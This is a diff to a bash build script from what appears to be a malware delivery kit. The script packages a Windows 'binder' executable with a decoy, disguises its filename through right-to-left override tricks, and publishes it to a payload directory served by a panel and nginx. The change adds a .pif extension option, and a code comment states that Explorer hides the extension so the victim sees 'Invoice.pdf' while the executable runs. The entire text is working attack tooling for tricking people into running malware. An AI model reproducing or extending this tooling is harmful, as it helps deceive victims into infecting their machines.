@@ -27,7 +27,7 @@ INC="$SYSROOT/include"
 LIB="$SYSROOT/lib/x86_64-unknown-windows-msvc"
 TRIPLE="x86_64-pc-windows-msvc"
 
-TYPE="pdf"; DECOY=""; NAME=""; PAD=""; BUILD_ID=""; FETCH=0; PLAIN=0
+TYPE="pdf"; DECOY=""; NAME=""; PAD=""; BUILD_ID=""; FETCH=0; PLAIN=0; EXT="exe"
 while [[ $# -gt 0 ]]; do
     case "$1" in
         --type) TYPE="$2"; shift 2;;
@@ -37,6 +37,7 @@ while [[ $# -gt 0 ]]; do
         --pad) PAD="$2"; shift 2;;
         --fetch) FETCH=1; shift;;
         --plain) PLAIN=1; shift;;
+        --ext) EXT="$2"; shift 2;;
         *) echo "[!] unknown arg $1" >&2; exit 1;;
     esac
 done
@@ -143,21 +144,35 @@ fi
 mkdir -p "/srv/payload/$BUILD_ID/binders"
 RTLO_ARGS=()
 [[ "$PLAIN" == "1" ]] && RTLO_ARGS=(--plain)
+if [[ "$EXT" == "pif" ]]; then
+    # .pif is always hidden by Explorer and executes the PE directly - no
+    # RTLO needed, "Invoice.pdf" is what the victim sees.
+    cp -f "$OUT/binders/binder_$BUILD_ID.exe" "$OUT/binders/$NAME.pif"
+    rm -f "$OUT/binders/binder_$BUILD_ID.exe"
+else
 python3 tools/rtlo_name.py --move ${RTLO_ARGS[@]} \
     --file "$OUT/binders/binder_$BUILD_ID.exe" \
     --name "$NAME"
+fi
 
 # Publish: the renamed file sits in out/binders after the move — push it to
 # the build's public binders dir where the panel and nginx serve it from.
 # Publish exactly the file this run produced.
-FINAL="$(python3 tools/rtlo_name.py --print-name ${RTLO_ARGS[@]} --name "$NAME" )"
+if [[ "$EXT" == "pif" ]]; then
+    FINAL="$NAME.pif"
+else
+    FINAL="$(python3 tools/rtlo_name.py --print-name ${RTLO_ARGS[@]} --name "$NAME" )"
+fi
 if [[ ! -f "$OUT/binders/$FINAL" ]]; then
     echo "[!] packaging failed - expected $FINAL after RTLO rename" >&2
     exit 1
 fi
 cp -f "$OUT/binders/$FINAL" "/srv/payload/$BUILD_ID/binders/"
 
-RENDERED="$(python3 tools/rtlo_name.py --render-only ${RTLO_ARGS[@]} --name "$NAME"  2>/dev/null || true)"
+RENDERED="$NAME"
+if [[ "$EXT" != "pif" ]]; then
+    RENDERED="$(python3 tools/rtlo_name.py --render-only ${RTLO_ARGS[@]} --name "$NAME"  2>/dev/null || true)"
+fi
 
 echo "[+] binder published: /srv/payload/$BUILD_ID/binders/$FINAL"
 echo "    renders as: $RENDERED"
